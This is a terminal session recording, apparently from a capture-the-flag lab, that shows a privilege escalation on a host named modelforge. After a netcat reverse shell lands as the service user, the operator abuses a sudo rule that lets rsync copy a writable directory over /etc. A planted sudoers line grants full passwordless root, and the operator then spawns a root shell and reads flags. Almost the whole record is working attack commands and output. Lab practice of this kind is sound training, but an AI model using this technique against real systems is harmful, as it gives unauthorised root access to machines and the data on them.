@@ -1,0 +1,123 @@
+Script started on 2026-12-04 08:00:19+03:00 [COMMAND="rlwrap nc -nlvp 8008" TERM="xterm-256color" TTY="/dev/pts/6" COLUMNS="119" LINES="29"]
+[?2004hlistening on [any] 8008 ...
+[Kconnect to [172.17.174.54] from (UNKNOWN) [172.17.160.1] 53126
+bash: cannot set terminal process group (801): Inappropriate ioctl for device
+[Kbash: no job control in this shell
+modelsvc@modelforge:/$ [Kmodelsvc@modelforge:/$ [K[?2004hmodelsvc@modelforge:/$ ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kls[Kls[Kls
+bin
+boot
+dev
+etc
+home
+initrd.img
+initrd.img.old
+lib
+lib64
+lost+found
+media
+mnt
+opt
+proc
+root
+run
+sbin
+srv
+sys
+tmp
+usr
+var
+vmlinuz
+vmlinuz.old
+modelsvc@modelforge:/$ [Kmodelsvc@modelforge:/$ [K[?2004hmodelsvc@modelforge:/$ cd[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcd
+[Kcd[Kcd[Kcd
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kls[Kls[Kls
+flag2.txt
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ cat flag2.txt[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat flag2.txt
+[Kcat flag2.txt[Kcat flag2.txt[Kcat flag2.txt
+THM{h0st_h00k_3sc4p3}
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ sudo -l[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hsudo -l
+[Ksudo -l[Ksudo -l[Ksudo -l
+Matching Defaults entries for modelsvc on modelforge:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin,
+    use_pty
+
+User modelsvc may run the following commands on modelforge:
+    (root) NOPASSWD: /usr/bin/rsync -rlptD /opt/modelforge/shared-registry/etc/
+        /etc/
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ [7mls /opt/modelforge/shared-registry[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls /opt/modelforge/shared-registry
+[Kls /opt/modelforge/shared-registry[Kls /opt/modelforge/shared-registry[Kls /opt/modelforge/shared-registry
+hooks
+notes.txt
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ [7mls /etc/sudoers.d[27m[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls /etc/sudoers.d
+[Kls /etc/sudoers.d[Kls /etc/sudoers.d[Kls /etc/sudoers.d
+modelsvc
+README
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ [7mmkdir -p /opt/modelforge/shared-registry/etc/sudoers.d[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hmkdir -p /opt/modelforge/shared-registry/etc/sudoers.d
+[Kmkdir -p /opt/modelforge/shared-registry/etc/sudoers.d[Kmkdir -p /opt/modelforge/shared-registry/etc/sudoers.d[Kmkdir -p /opt/modelforge/shared-registry/etc/sudoers.d
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ [7mecho 'modelsvc ALL=(ALL) NOPASSWD: ALL' > /opt/modelforge/shared-registry/etc/sudoers.d/modelsvc[27m [A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004hecho 'modelsvc ALL=(ALL) NOPASSWD: ALL' > /opt/modelforge/shared-registry/etc/sudoers.d/modelsvc
+[K<t/modelforge/shared-registry/etc/sudoers.d/modelsvc[K<t/modelforge/shared-registry/etc/sudoers.d/modelsvc[K<t/modelforge/shared-registry/etc/sudoers.d/modelsvc
+modelsvc@modelforge:~$ [Kmodelsvc@modelforge:~$ [K[?2004hmodelsvc@modelforge:~$ cd [7m/opt/modelforge/shared-registry/etc/sudoers.d[27m[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[7mcd [27m/opt/modelforge/shared-registry/etc/sudoers.d[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcd /opt/modelforge/shared-registry/etc/sudoers.d
+[Kcd /opt/modelforge/shared-registry/etc/sudoers.d[Kcd /opt/modelforge/shared-registry/etc/sudoers.d[Kcd /opt/modelforge/shared-registry/etc/sudoers.d
+modelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [K[?2004hmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kls[Kls[Kls
+modelsvc
+modelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [K[?2004hmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ cat modelsc[Kvc[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat modelsvc
+[K<elforge/shared-registry/etc/sudoers.d$ cat modelsvc               [K<elforge/shared-registry/etc/sudoers.d$ cat modelsvc[K<elforge/shared-registry/etc/sudoers.d$ cat modelsvc               
+modelsvc ALL=(ALL) NOPASSWD: ALL
+modelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [K/shared-registry[?2004hmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [7msudo /usr/bin/rsync -rlptD /opt/modelforge/shared-re[27m[7mg[27m[7mistry/etc/ /etc/[27m[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K
+[K[A[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[?2004hsudo /usr/bin/rsync -rlptD /opt/modelforge/shared-registry/etc/ /etc/
+[K<c -rlptD /opt/modelforge/shared-registry/etc/ /etc/               [K<c -rlptD /opt/modelforge/shared-registry/etc/ /etc/[K<c -rlptD /opt/modelforge/shared-registry/etc/ /etc/               
+modelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [K[?2004hmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [7msudo -l[27m[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hsudo -l
+[Ksudo -l[Ksudo -l[Ksudo -l
+Matching Defaults entries for modelsvc on modelforge:
+    env_reset, mail_badpass,
+    secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin,
+    use_pty
+
+User modelsvc may run the following commands on modelforge:
+    (ALL) NOPASSWD: ALL
+modelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [K[?2004hmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [7msudo su[27m[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hsudo su
+[Ksudo su[Ksudo su[Ksudo su
+[K[K[?2004hid[?2004l[K[?2004hid
+[Kuid=0(root) gid=0(root) groups=0(root)
+[K[K[?2004hwhich python[?2004l[K[?2004hwhich python
+[K[K[?2004hpython [K3 --version[?2004l[K[?2004hpython3 --version
+[KPython 3.11.2
+[K[K[?2004h[7mpython -c 'import pty; pty.spawn("/bin/bash")'[27m[?2004l[K[?2004hpython -c 'import pty; pty.spawn("/bin/bash")'
+[Kbash: line 4: python: command not found
+[K[K[?2004h[7mpython3 -c 'import pty; pty.spawn("/bin/bash")'[27m[?2004l[K[?2004hpython3 -c 'import pty; pty.spawn("/bin/bash")'
+[Kroot@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d# [Kroot@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d# [K[?2004hroot@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d# cd [?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcd 
+[Kcd [Kcd [Kcd 
+root@modelforge:~# [Kroot@modelforge:~# [K[?2004hroot@modelforge:~# ls[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls
+[Kls[Kls[Kls
+flag3.txt
+root@modelforge:~# [Kroot@modelforge:~# [K[?2004hroot@modelforge:~# cat flag3.txt[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hcat flag3.txt
+[Kcat flag3.txt
+[KTHM{rsync_3tc_0wnz_r00t}
+root@modelforge:~# [Kroot@modelforge:~# [K[?2004hroot@modelforge:~# ls -L[Kal[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls -al
+[Kls -al
+total 24
+drwx------  3 root root 4096 Aug 19 23:41 .
+drwxr-xr-x 18 root root 4096 Aug 19 23:41 ..
+-rw-r--r--  1 root root  571 Apr 10  2021 .bashrc
+-rw-------  1 root root   25 Aug 19 23:41 flag3.txt
+-rw-r--r--  1 root root  161 Jul  9  2019 .profile
+drwx------  2 root root 4096 Aug 19 23:37 .ssh
+[Kroot@modelforge:~# [Kroot@modelforge:~# [K[?2004hroot@modelforge:~# ls -al .ssh[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hls -al .ssh
+[Kls -al .ssh
+[Ktotal 8
+drwx------ 2 root root 4096 Aug 19 23:37 .
+drwx------ 3 root root 4096 Aug 19 23:41 ..
+root@modelforge:~# [Kroot@modelforge:~# [K[?2004hroot@modelforge:~# exit[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hexit
+[Kexit
+exit
+[K[K[?2004hexit[?2004l[K[?2004hexit
+[Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [Kmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ [K[?2004hmodelsvc@modelforge:/opt/modelforge/shared-registry/etc/sudoers.d$ exit[?2004l[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[K[?2004hexit
+[Kexit
+exit
+[?2004l
+Script done on 2026-12-04 08:14:45+03:00 [COMMAND_EXIT_CODE="0"]
